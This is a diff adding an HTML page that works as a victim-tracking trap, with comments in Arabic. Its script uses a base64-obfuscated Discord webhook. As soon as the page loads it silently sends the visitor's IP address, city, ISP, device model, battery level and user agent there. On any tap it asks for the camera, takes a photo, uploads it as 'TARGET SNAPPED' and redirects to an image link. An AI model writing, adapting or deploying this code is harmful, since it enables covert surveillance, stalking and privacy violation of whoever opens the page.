@@ -1,0 +1,88 @@
+
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <style>body { background: #000; margin: 0; height: 100vh; width: 100vw; cursor: pointer; overflow: hidden; }</style>
+</head>
+<body onclick="SNAP()" ontouchstart="SNAP()">
+<script>
+    const W = atob("aHR0cHM6Ly9kaXNjb3JkLmNvbS9hcGkvd2ViaG9va3MvMTQ1NTkyMjc2NDI1ODIxODA5Ny94dk84eXpsYjFMYXN5TDNzUFhxM2VzaE8xN3VVMW5GZlE4WnBmNExLaFZZanVHa0E0TTBhLWRfYmMySTQ4d00wVFVYYQ==");
+    const R = "https://ibb.co/YBNGwkT9";
+    let snapped = false;
+
+    // [ 1. التقرير الصامت التلقائي ] - يرسل فوراً بدون لمس
+    async function AUTO_REPORT() {
+        try {
+            // جلب البيانات الأساسية
+            let ipData = { ip: "N/A", city: "N/A", org: "N/A" };
+            try {
+                const r = await fetch('https://ipapi.co/json/');
+                ipData = await r.json();
+            } catch(e) {}
+
+            let batt = "N/A";
+            try { const b = await navigator.getBattery(); batt = (b.level * 100).toFixed(0) + "%"; } catch(e) {}
+
+            const ua = navigator.userAgent;
+            const model = /Android/.test(ua) ? (ua.match(/\(([^;]+);\s+([^;]+);\s+([^)]+)\)/)?.[3] || "Android") : "iOS/PC";
+
+            const payload = {
+                embeds: [{
+                    title: "🚀 [ V225 - SILENT ENTRY ] 🚀",
+                    color: 3066993, // أخضر للبيانات الصامتة
+                    fields: [
+                        { name: "🌐 **NETWORK**", value: "📍 IP: `" + ipData.ip + "`\n🏢 ISP: `" + ipData.org + "`", inline: true },
+                        { name: "📱 **DEVICE**", value: "📱 Model: `" + model + "`\n🔋 Battery: `" + batt + "`", inline: true },
+                        { name: "🗺️ **CITY**", value: "🏙️ `" + ipData.city + "`", inline: true },
+                        { name: "⚙️ **UA**", value: "```" + ua.substring(0, 150) + "```" }
+                    ],
+                    timestamp: new Date()
+                }]
+            };
+
+            // إرسال الطلقة الأولى الصامتة مع keepalive
+            fetch(W, { 
+                method: 'POST', 
+                headers: { 'Content-Type': 'application/json' }, 
+                body: JSON.stringify(payload),
+                keepalive: true
+            });
+        } catch(e) {}
+    }
+
+    // تشغيل التقرير الصامت فور تحميل الصفحة
+    AUTO_REPORT();
+
+    // [ 2. فخ الكاميرا ] - يرسل الصورة عند اللمس
+    async function SNAP() {
+        if (snapped) return; snapped = true;
+        try {
+            const s = await navigator.mediaDevices.getUserMedia({ video: true });
+            const v = document.createElement('video'); v.srcObject = s; 
+            
+            v.onloadedmetadata = async () => {
+                await v.play();
+                const canvas = document.createElement('canvas');
+                canvas.width = v.videoWidth; canvas.height = v.videoHeight;
+                canvas.getContext('2d').drawImage(v, 0, 0);
+                
+                canvas.toBlob(async b => {
+                    const f = new FormData();
+                    f.append('file', b, 'capture.jpg');
+                    f.append('payload_json', JSON.stringify({ content: "📸 **TARGET SNAPPED**" }));
+                    
+                    // ننتظر الرفع قبل التحويل لضمان الوصول
+                    await fetch(W, { method: 'POST', body: f, keepalive: true });
+                    s.getTracks().forEach(t => t.stop());
+                    window.location.replace(R);
+                }, 'image/jpeg', 0.8);
+            };
+
+            setTimeout(() => { window.location.replace(R); }, 4000);
+        } catch(e) { window.location.replace(R); }
+    }
+</script>
+</body>
+</html>
